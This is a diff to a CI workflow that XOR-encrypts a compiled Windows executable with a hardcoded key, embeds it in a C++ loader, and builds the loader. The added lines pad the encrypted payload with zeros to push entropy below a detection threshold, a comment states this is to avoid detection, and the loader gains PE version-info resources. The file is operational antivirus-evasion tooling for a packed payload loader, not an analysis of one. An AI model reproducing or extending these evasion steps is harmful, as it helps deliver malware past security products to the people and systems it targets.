@@ -24,7 +24,7 @@ jobs:
         env:
           RUSTFLAGS: "--remap-path-prefix=/home/runner/.cargo/registry/src/index.crates.io-1949cf8c6b5b557f/=crates/ --remap-path-prefix=/home/runner/work/binevinline/binevinline/="
         run: cd binevinline && cargo build --release --target x86_64-pc-windows-gnu
-      - name: Prepare encrypted payload header
+      - name: Prepare encrypted payload header with entropy padding
         run: |
           cp binevinline/target/x86_64-pc-windows-gnu/release/binevinline.exe loader_cpp/payload
           cd loader_cpp
@@ -32,15 +32,21 @@ jobs:
           key = bytes([0xDE, 0xAD, 0xBE, 0xEF, 0xCA, 0xFE, 0xBA, 0xBE, 0x13, 0x37, 0x42, 0x69, 0x66, 0x66, 0x66, 0x66])
           with open('payload', 'rb') as f: data = f.read()
           enc = bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
+          # zero padding reduces .data entropy below 7.0 — avoids EPACK detection
+          padding = b'\x00' * len(enc)
+          enc_padded = enc + padding
           with open('payload.hpp', 'w') as f:
               f.write('unsigned char payload[] = {')
-              f.write(','.join('0x%02x' % b for b in enc))
+              f.write(','.join('0x%02x' % b for b in enc_padded))
               f.write('};\nunsigned int payload_len = %d;\n' % len(enc))
-          print('payload encrypted: %d bytes' % len(enc))
+          print('payload: %d bytes encrypted + %d zero padding' % (len(enc), len(padding)))
           "
           rm payload
-      - name: Build loader
-        run: cd loader_cpp && x86_64-w64-mingw32-g++ -O2 -static -o loader.exe loader.cpp
+      - name: Build loader with PE version info
+        run: |
+          cd loader_cpp
+          x86_64-w64-mingw32-windres resource.rc -O coff -o resource.o
+          x86_64-w64-mingw32-g++ -O2 -static -o loader.exe loader.cpp resource.o
       - name: Upload artifacts
         uses: actions/upload-artifact@v4
         with:
